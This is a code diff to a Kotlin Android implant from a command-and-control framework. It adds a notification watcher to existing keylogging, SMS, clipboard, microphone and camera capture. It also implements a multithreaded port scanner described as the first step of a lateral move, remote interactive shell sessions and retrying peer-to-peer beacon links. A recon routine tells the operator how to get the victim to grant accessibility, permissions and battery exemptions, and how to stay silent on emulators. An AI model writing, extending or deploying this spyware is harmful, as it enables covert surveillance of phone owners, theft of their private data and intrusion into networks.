@@ -24,9 +24,10 @@ object TaskRunner {
      * that answers "unsupported" is not a capability.
      */
     val CAPABILITIES: List<String> = listOf(
-        "shell", "exec", "sysinfo", "recon", "ls", "download", "cat", "upload",
-        "tail", "hash", "ps", "sleep", "exit", "kill", "ping", "tunnel",
-        "triage", "find", "netinfo", "env", "resolve", "touch", "pwd",
+        "shell", "exec", "sysinfo", "recon", "recon.suggest", "ls", "download", "cat", "upload",
+        "tail", "hash", "ps", "proc.kill", "sleep", "exit", "kill", "ping", "tunnel", "p2p",
+        "session.open", "session.input", "session.close",
+        "triage", "find", "netinfo", "scan", "env", "resolve", "touch", "pwd",
         "persist", "unpersist", "persist.list", "persist.verify",
         "persist.migrate", "persist.health",
         "evade.report", "evade.posture", "evade.profile", "evade.killswitch", "evade.shape",
@@ -37,7 +38,7 @@ object TaskRunner {
         "gps.locate", "wifi.dump", "bluetooth.scan", "contacts.dump",
         "sms.dump", "call.logs", "emulator.detect",
         // the watchers: the things that happen without the operator asking
-        "sms.watch", "clipboard.sniff", "keylog", "keylog.file",
+        "sms.watch", "clipboard.sniff", "keylog", "keylog.file", "notifications.watch",
         // the ears and the eyes
         "media.mic", "media.camera", "live.screen", "ui.stream",
         // the false screen, the databases and the end of it
@@ -392,7 +393,7 @@ object TaskRunner {
             "tail" -> tail(path, args.field("lines")?.long() ?: 20L)
             "hash" -> hash(path)
             "ps" -> processList()
-            "proc.kill" -> unsupported("proc.kill", "the implant does not kill processes by itself")
+            "proc.kill" -> procKill(args)
             "sleep" -> Outcome(0, "sleep interval updated\n".toByteArray(), "")
             "exit", "kill" -> Outcome(0, "beacon exiting\n".toByteArray(), "")
             "ping" -> Outcome(0, "pong\n".toByteArray(), "")
@@ -484,6 +485,7 @@ object TaskRunner {
             // again as soon as something arrives.
             "sms.watch" -> watch("sms", args)
             "clipboard.sniff" -> watch("clipboard", args)
+            "notifications.watch" -> watch("notifications", args, "notifications.watch")
 
             // ---- the ears and the eyes -------------------------------------
             "media.mic" -> media("media.mic", args)
@@ -541,9 +543,12 @@ object TaskRunner {
             )
             "touch" -> touch(path)
             "evade.shape" -> evasionShape(args)
-            "hygiene.process" -> unsupported("hygiene.process", "the process hygiene needs the desktop implant")
-            "scan" -> unsupported("scan", "network scanning needs the desktop implant")
-            "recon.suggest" -> unsupported("recon.suggest", "the suggestions need the desktop implant")
+            "hygiene.process" -> unsupported(
+                "hygiene.process",
+                "the name of a process on the phone is its package, and the platform does not let an application change it; a working directory has no meaning there",
+            )
+            "scan" -> scanImpl(args)
+            "recon.suggest" -> reconSuggest(args)
             "domain.map" -> unsupported("domain.map", "the domain map needs the desktop implant")
             "wmi.exec" -> unsupported("wmi.exec", "the remote execution needs the desktop implant")
             "smb.exec" -> unsupported("smb.exec", "the remote execution needs the desktop implant")
@@ -551,7 +556,7 @@ object TaskRunner {
             "dcom.exec" -> unsupported("dcom.exec", "the remote execution needs the desktop implant")
             "ldap.query" -> unsupported("ldap.query", "the remote execution needs the desktop implant")
             "ssh.exec" -> unsupported("ssh.exec", "the remote execution needs the desktop implant")
-            "p2p" -> unsupported("p2p", "peer links need the desktop implant")
+            "p2p" -> peerLink(args)
             "bof" -> unsupported("bof", "COFF modules are a Windows capability")
             "ext" -> unsupported("ext", "extensions are a Windows capability")
             "wasm" -> unsupported("wasm", "webassembly modules are a Windows capability")
@@ -561,11 +566,14 @@ object TaskRunner {
             "creds" -> credentials(args)
             "token" -> unsupported("token", "token impersonation is a Windows capability")
             "privesc" -> privilegeState()
-            "vpn" -> unsupported("vpn", "the layer-3 tunnel needs a tun device")
+            "vpn" -> unsupported(
+                "vpn",
+                "a packet tunnel needs a service of the platform and the consent of the user; the implant forwards streams instead (tunnel)",
+            )
             "update" -> updateImplant(args)
-            "session.open" -> unsupported("session.open", "an interactive session needs the desktop implant")
-            "session.input" -> unsupported("session.input", "an interactive session needs the desktop implant")
-            "session.close" -> unsupported("session.close", "an interactive session needs the desktop implant")
+            "session.open" -> sessionOpen(args)
+            "session.input" -> sessionInput(args)
+            "session.close" -> sessionClose(args)
             "keylog" -> watch("keylog", args, "keylog")
             "keylog.file" -> keylogFile(args)
             "registry" -> unsupported("registry", "android has no windows registry")
@@ -841,6 +849,7 @@ object TaskRunner {
                 val text = when (kind) {
                     "sms" -> SmsWatch.start(ctx)
                     "keylog" -> KeylogWatch.start(ctx)
+                    "notifications" -> NotificationsWatch.start(ctx)
                     else -> ClipboardWatch.start(ctx)
                 }
                 Outcome(0, text.toByteArray(), "").with("watch", Upk.str(kind))
@@ -849,6 +858,7 @@ object TaskRunner {
                 val text = when (kind) {
                     "sms" -> SmsWatch.stop(ctx)
                     "keylog" -> KeylogWatch.stop()
+                    "notifications" -> NotificationsWatch.stop()
                     else -> ClipboardWatch.stop(ctx)
                 }
                 Outcome(0, text.toByteArray(), "").with("watch", Upk.str(kind))
@@ -868,6 +878,7 @@ object TaskRunner {
                 val text = when (kind) {
                     "sms" -> SmsWatch.status(ctx)
                     "keylog" -> KeylogWatch.status(ctx, label)
+                    "notifications" -> NotificationsWatch.status(ctx, label)
                     else -> ClipboardWatch.status(ctx, label)
                 }
                 Outcome(0, text.toByteArray(), "")
@@ -1078,6 +1089,464 @@ object TaskRunner {
                 "update: the installation could not start: ${t.message ?: "the system refused"}",
             )
         }
+    }
+
+    /**
+     * Which hosts answer: the first step of a lateral move.
+     *
+     * The same scan the desktop runs, on the sockets of the platform: a
+     * target (one address or a block), a list of ports, a fan-out of
+     * sixteen workers, and the open ones sorted.  The bounds are the
+     * desktop's bounds.
+     */
+    private fun scanImpl(args: Upk): Outcome {
+        val target = args.field("host")?.text() ?: ""
+        if (target.isEmpty()) return Outcome(2, ByteArray(0), "scan requires args.host")
+        val timeoutMs = (args.field("timeout_ms")?.long() ?: 800L).coerceIn(1, 10_000L).toInt()
+        val maxHosts = (args.field("max_hosts")?.long() ?: 256L).coerceIn(1, 4096L).toInt()
+        val hosts = try {
+            expandTarget(target, maxHosts)
+        } catch (e: IllegalArgumentException) {
+            return Outcome(2, ByteArray(0), e.message ?: "scan: bad target")
+        }
+        val ports = try {
+            parsePorts(args.field("ports")?.text() ?: "22,80,443")
+        } catch (e: IllegalArgumentException) {
+            return Outcome(2, ByteArray(0), e.message ?: "scan: bad ports")
+        }
+        val probes = ArrayList<Pair<java.net.InetAddress, Int>>(hosts.size * ports.size)
+        for (host in hosts) {
+            for (port in ports) {
+                probes.add(host to port)
+            }
+        }
+        val total = probes.size
+        val found = java.util.Collections.synchronizedList(
+            mutableListOf<Pair<java.net.InetAddress, Int>>(),
+        )
+        val next = java.util.concurrent.atomic.AtomicInteger(0)
+        val workers = minOf(16, maxOf(1, total))
+        val pool = java.util.concurrent.Executors.newFixedThreadPool(workers)
+        try {
+            val jobs = ArrayList<java.util.concurrent.Future<*>>()
+            repeat(workers) {
+                jobs.add(pool.submit {
+                    while (true) {
+                        val idx = next.getAndIncrement()
+                        if (idx >= total) break
+                        val (ip, port) = probes[idx]
+                        try {
+                            java.net.Socket().use { socket ->
+                                socket.connect(java.net.InetSocketAddress(ip, port), timeoutMs)
+                                found.add(ip to port)
+                            }
+                        } catch (_: Throwable) {
+                            // A closed port and a silent host look alike.
+                        }
+                    }
+                })
+            }
+            for (job in jobs) job.get()
+        } finally {
+            pool.shutdownNow()
+        }
+        val open = found.sortedWith { a, b ->
+            val byAddress = compareAddresses(a.first, b.first)
+            if (byAddress != 0) byAddress else a.second.compareTo(b.second)
+        }
+        val out = StringBuilder()
+        for ((ip, port) in open) {
+            out.append("${Addr.hostPort(ip.hostAddress ?: "", port)} open\n")
+        }
+        out.append(
+            "${open.size} open of $total probes (${hosts.size} hosts x ${ports.size} ports)\n",
+        )
+        return Outcome(0, out.toString().toByteArray(), "")
+            .with("open", Upk.num(open.size.toLong()))
+            .with("probes", Upk.num(total.toLong()))
+    }
+
+    /** The addresses a scan target names: one address, or a block of it. */
+    private fun expandTarget(target: String, cap: Int): List<java.net.InetAddress> {
+        val slash = target.indexOf('/')
+        val addrPart = if (slash >= 0) target.substring(0, slash) else target
+        val bitsPart = if (slash >= 0) target.substring(slash + 1) else null
+        if (addrPart.contains(':')) {
+            val base = try {
+                java.net.InetAddress.getByName(addrPart)
+            } catch (t: Throwable) {
+                throw IllegalArgumentException("scan $addrPart: ${t.message}")
+            }
+            val bits = parsePrefix(bitsPart, 128, target)
+            val total = java.math.BigInteger.ONE.shiftLeft(128 - bits)
+            val count = minOf(total, java.math.BigInteger.valueOf(cap.toLong()))
+            val baseInt = java.math.BigInteger(1, base.address)
+            val out = ArrayList<java.net.InetAddress>(count.toInt())
+            var i = java.math.BigInteger.ZERO
+            while (i < count) {
+                out.add(inet6(baseInt.add(i)))
+                i = i.add(java.math.BigInteger.ONE)
+            }
+            return out
+        }
+        val octets = addrPart.split('.')
+        if (octets.size != 4) {
+            throw IllegalArgumentException("scan $addrPart: not an address")
+        }
+        var base = 0L
+        for (octet in octets) {
+            val value = octet.toIntOrNull()
+                ?: throw IllegalArgumentException("scan $addrPart: not an address")
+            if (value !in 0..255) {
+                throw IllegalArgumentException("scan $addrPart: not an address")
+            }
+            base = (base shl 8) or value.toLong()
+        }
+        val bits = parsePrefix(bitsPart, 32, target)
+        val mask = if (bits == 0) 0L else (0xFFFF_FFFFL shl (32 - bits)) and 0xFFFF_FFFFL
+        val network = base and mask
+        val total = 1L shl (32 - bits)
+        val count = minOf(total, cap.toLong())
+        val out = ArrayList<java.net.InetAddress>(count.toInt())
+        var i = 0L
+        while (i < count) {
+            val v = ((network + i) and 0xFFFF_FFFFL).toInt()
+            out.add(
+                java.net.InetAddress.getByAddress(
+                    byteArrayOf(
+                        (v ushr 24).toByte(),
+                        (v ushr 16).toByte(),
+                        (v ushr 8).toByte(),
+                        v.toByte(),
+                    ),
+                ),
+            )
+            i++
+        }
+        return out
+    }
+
+    /** The prefix length of a scan target, checked like the desktop checks it. */
+    private fun parsePrefix(bitsPart: String?, max: Int, target: String): Int {
+        if (bitsPart == null) return max
+        val bits = bitsPart.toIntOrNull()
+            ?: throw IllegalArgumentException("scan $target: bad prefix length")
+        if (bits !in 0..max) {
+            throw IllegalArgumentException("scan $target: the prefix length is out of range")
+        }
+        return bits
+    }
+
+    /** The address a big integer names, in the sixteen bytes of IPv6. */
+    private fun inet6(value: java.math.BigInteger): java.net.InetAddress {
+        val bytes = value.toByteArray()
+        val copy = if (bytes.size > 16) bytes.copyOfRange(bytes.size - 16, bytes.size) else bytes
+        val padded = ByteArray(16)
+        copy.copyInto(padded, 16 - copy.size)
+        return java.net.InetAddress.getByAddress(padded)
+    }
+
+    /** The ports of a scan: a list, ranges allowed, at most 256 of them. */
+    private fun parsePorts(spec: String): List<Int> {
+        val out = ArrayList<Int>()
+        for (raw in spec.split(',')) {
+            val part = raw.trim()
+            if (part.isEmpty()) continue
+            val dash = part.indexOf('-')
+            if (dash >= 0) {
+                val lo = part.substring(0, dash).trim().toIntOrNull()
+                val hi = part.substring(dash + 1).trim().toIntOrNull()
+                if (lo == null || hi == null || hi < lo || hi > 65535) {
+                    throw IllegalArgumentException("scan: bad port range $part")
+                }
+                var port = lo
+                while (port <= hi) {
+                    out.add(port)
+                    if (out.size >= 256) return out
+                    port++
+                }
+            } else {
+                val port = part.toIntOrNull()
+                    ?: throw IllegalArgumentException("scan: bad port range $part")
+                if (port !in 0..65535) {
+                    throw IllegalArgumentException("scan: bad port range $part")
+                }
+                out.add(port)
+                if (out.size >= 256) return out
+            }
+        }
+        return out
+    }
+
+    /** Addresses in the order the scan reports them: by their bytes. */
+    private fun compareAddresses(a: java.net.InetAddress, b: java.net.InetAddress): Int {
+        val left = a.address
+        val right = b.address
+        val shared = minOf(left.size, right.size)
+        for (i in 0 until shared) {
+            val diff = (left[i].toInt() and 0xFF) - (right[i].toInt() and 0xFF)
+            if (diff != 0) return diff
+        }
+        return left.size - right.size
+    }
+
+    /** Open an interactive shell and say what it said at once. */
+    private fun sessionOpen(args: Upk): Outcome {
+        val cmd = args.field("cmd")?.text() ?: ""
+        return try {
+            val (id, greeting) = Sessions.open(cmd)
+            Outcome(0, greeting.toByteArray(), "").with("session", Upk.str(id))
+        } catch (e: IllegalArgumentException) {
+            Outcome(2, ByteArray(0), e.message ?: "session.open: the shell could not be started")
+        }
+    }
+
+    /** Write to an open session and bring back what it answered. */
+    private fun sessionInput(args: Upk): Outcome {
+        val id = args.field("session")?.text() ?: ""
+        val data = args.field("data")?.bytes()
+            ?: (args.field("data")?.text()?.toByteArray() ?: ByteArray(0))
+        return try {
+            val produced = Sessions.input(id, data)
+            Outcome(0, produced.toByteArray(), "").with("session", Upk.str(id))
+        } catch (e: IllegalArgumentException) {
+            Outcome(2, ByteArray(0), e.message ?: "session.input: unknown session")
+        }
+    }
+
+    /** Close an open session and end its shell. */
+    private fun sessionClose(args: Upk): Outcome {
+        val id = args.field("session")?.text() ?: ""
+        return try {
+            Sessions.close(id)
+            Outcome(0, ByteArray(0), "").with("session", Upk.str(id))
+        } catch (e: IllegalArgumentException) {
+            Outcome(2, ByteArray(0), e.message ?: "session.close: unknown session")
+        }
+    }
+
+    /**
+     * Whether a proc.kill task names this very application.
+     *
+     * The beacon asks before it treats the task as an exit: ending this
+     * application is the one process the platform allows the implant to
+     * end, and it ends the way exit ends -- with the persistence taken
+     * away and the server told.
+     */
+    fun targetsSelf(args: Upk): Boolean {
+        val pid = args.field("pid")?.long() ?: 0L
+        if (pid > 0L) return pid == android.os.Process.myPid().toLong()
+        val name = args.field("name")?.text() ?: ""
+        if (name.isEmpty()) return false
+        return name == ownProcessName()
+    }
+
+    /** The name the platform gives this process. */
+    private fun ownProcessName(): String {
+        val ctx = context?.android ?: return ""
+        val manager = ctx.getSystemService(android.content.Context.ACTIVITY_SERVICE)
+            as? android.app.ActivityManager ?: return ""
+        val mine = android.os.Process.myPid()
+        return manager.runningAppProcesses?.firstOrNull { it.pid == mine }?.processName ?: ""
+    }
+
+    /**
+     * End a process by its pid or its name.
+     *
+     * The platform allows an application to end only its own processes,
+     * so the one target that can be honoured is this application itself;
+     * every other target is refused with the reason, the way the ledgers
+     * of the phone are refused.
+     */
+    private fun procKill(args: Upk): Outcome {
+        val pid = args.field("pid")?.long() ?: 0L
+        val name = args.field("name")?.text() ?: ""
+        if (pid == 0L && name.isEmpty()) {
+            return Outcome(2, ByteArray(0), "proc.kill needs a pid or a name")
+        }
+        if (targetsSelf(args)) {
+            return Outcome(0, "beacon exiting\n".toByteArray(), "")
+        }
+        val what = if (pid > 0L) "process $pid" else "process \"$name\""
+        return Outcome(
+            2,
+            ByteArray(0),
+            "proc.kill: the platform allows an application to end only its own " +
+                "processes; $what is not this application",
+        )
+    }
+
+    /**
+     * The peer link: a listener for another beacon, or a link out to one.
+     *
+     * The same two shapes the desktop answers: `listen` binds and reports
+     * the address, `connect` tries to carry a link to the host and keeps
+     * trying on its own thread, the way the desktop thread does.
+     */
+    private fun peerLink(args: Upk): Outcome {
+        val ctx = context ?: return Outcome(2, ByteArray(0), "p2p: the phone has no context")
+        val action = args.field("action")?.text() ?: "connect"
+        val host = args.field("host")?.text() ?: ""
+        val port = (args.field("port")?.long() ?: 0L).toInt()
+        return when (action) {
+            "listen" -> {
+                val bind = if (host.isEmpty()) "0.0.0.0:$port" else Addr.hostPort(host, port)
+                try {
+                    val address = Peer.listenPeer(bind, ctx.psk, ctx.agentId) { message ->
+                        ctx.log(message)
+                    }
+                    Outcome(0, "p2p listener on $address\n".toByteArray(), "")
+                        .with("bind", Upk.str(address))
+                } catch (t: Throwable) {
+                    Outcome(
+                        2,
+                        ByteArray(0),
+                        "p2p: the listener could not bind $bind: ${t.message}",
+                    )
+                }
+            }
+            else -> {
+                if (host.isEmpty() || port == 0) {
+                    return Outcome(2, ByteArray(0), "p2p requires args.host and args.port")
+                }
+                val thread = Thread({
+                    while (true) {
+                        try {
+                            Peer.connectPeer(host, port, ctx.psk, ctx.agentId) { message ->
+                                ctx.log(message)
+                            }
+                        } catch (t: Throwable) {
+                            ctx.log("p2p link failed: ${t.message}")
+                        }
+                        try {
+                            Thread.sleep(15_000)
+                        } catch (_: InterruptedException) {
+                            break
+                        }
+                    }
+                }, "umbra-p2p")
+                thread.isDaemon = true
+                thread.start()
+                Outcome(0, "p2p link to $host:$port opened\n".toByteArray(), "")
+                    .with("host", Upk.str(host))
+                    .with("port", Upk.num(port.toLong()))
+            }
+        }
+    }
+
+    /**
+     * What the phone suggests the operator do next.
+     *
+     * The desktop suggests from the findings of its profiles; the phone
+     * suggests from its own signals: the grants it does not hold, the
+     * services the user has not enabled, the battery that will kill it,
+     * and the emulator it may be running in.  Findings that travel with
+     * the task are the desktop's -- the report says the phone made its
+     * own list.
+     */
+    private fun reconSuggest(args: Upk): Outcome {
+        val ctx = context?.android
+            ?: return Outcome(2, ByteArray(0), "recon.suggest: the phone has no context")
+        val items = mutableListOf<List<Any>>()
+        fun suggest(score: Long, title: String, why: String, kind: String, action: String) {
+            items.add(listOf(score, title, why, kind, action))
+        }
+        if (!Ui.isEnabled()) {
+            suggest(
+                70,
+                "enable the accessibility service",
+                "the window of the phone, the hand that presses its buttons and the typed text all come through it",
+                "ui.screen",
+                "it has to be turned on in the settings of the phone (host.guide lists the steps)",
+            )
+        }
+        if (!NotificationsWatch.listenerEnabled(ctx)) {
+            suggest(
+                60,
+                "enable the notification listener",
+                "the watcher of the notifications captures nothing while the platform keeps this application out of the shade",
+                "notifications.watch",
+                "turn this application on as a listener in the settings",
+            )
+        }
+        val grants = listOf(
+            Triple(
+                android.Manifest.permission.ACCESS_FINE_LOCATION,
+                "gps.locate",
+                "the location of the phone",
+            ),
+            Triple(android.Manifest.permission.READ_SMS, "sms.dump", "the messages of the phone"),
+            Triple(android.Manifest.permission.RECORD_AUDIO, "media.mic", "the microphone"),
+            Triple(android.Manifest.permission.CAMERA, "media.camera", "the camera"),
+            Triple(android.Manifest.permission.READ_CONTACTS, "contacts.dump", "the contacts of the phone"),
+        )
+        for ((permission, kind, label) in grants) {
+            if (ctx.checkSelfPermission(permission) !=
+                android.content.pm.PackageManager.PERMISSION_GRANTED
+            ) {
+                suggest(
+                    50,
+                    "grant $label",
+                    "the sense is refused by the platform until the user grants it",
+                    kind,
+                    "the guide of the host says how (host.guide)",
+                )
+            }
+        }
+        val power = ctx.getSystemService(android.content.Context.POWER_SERVICE)
+            as? android.os.PowerManager
+        if (power != null && !power.isIgnoringBatteryOptimizations(ctx.packageName)) {
+            suggest(
+                40,
+                "exempt the implant from the battery optimization",
+                "the system will suspend the beacon when the phone is idle, and the watchers with it",
+                "host.guide",
+                "the steps for this phone are in the guide of the host",
+            )
+        }
+        val posture = Evasion.classify()
+        if (posture.emulated) {
+            suggest(
+                65,
+                "the phone looks emulated",
+                posture.reasons.firstOrNull() ?: "the signals of an emulator are present",
+                "evade.posture",
+                "with silence_on_emulator on",
+            )
+        }
+        items.sortByDescending { it[0] as Long }
+        val values = items.map { item ->
+            Upk.map(
+                "title" to Upk.str(item[1] as String),
+                "why" to Upk.str(item[2] as String),
+                "score" to Upk.num(item[0] as Long),
+                "action" to Upk.str(item[4] as String),
+                "kind" to Upk.str(item[3] as String),
+            )
+        }
+        val text = StringBuilder("suggestions: ${items.size}\n")
+        if (args.field("findings") != null) {
+            text.append("suggestions: the findings that travelled with the task are the desktop's; the phone suggests from its own signals\n")
+        }
+        if (items.isNotEmpty()) {
+            text.append("\n")
+            for (item in items) {
+                text.append(String.format("  [%3d] %s\n", item[0], item[1]))
+                val why = item[2] as String
+                if (why.isNotEmpty()) {
+                    text.append("        $why\n")
+                }
+                text.append("        try: ${item[3]} ${item[4]}\n")
+            }
+        }
+        return Outcome(0, text.toString().toByteArray(), "")
+            .with(
+                "suggestions",
+                Upk.map(
+                    "suggestions" to Upk.Arr(values),
+                    "total" to Upk.num(items.size.toLong()),
+                ),
+            )
     }
 
     /**
